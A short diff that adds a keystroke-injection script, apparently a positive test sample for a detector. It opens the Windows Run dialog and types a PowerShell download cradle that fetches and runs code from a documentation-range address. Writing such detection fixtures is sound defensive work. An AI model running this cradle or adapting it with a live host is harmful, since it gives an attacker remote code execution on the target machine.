@@ -1,0 +1,7 @@
+REM PHL-D-002 positive 2: download cradle from the Run dialog
+REM 192.0.2.10 is a documentation address (RFC 5737), nothing is fetched
+DELAY 2000
+GUI r
+DELAY 700
+STRING powershell -nop -c "IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.10/a')"
+ENTER
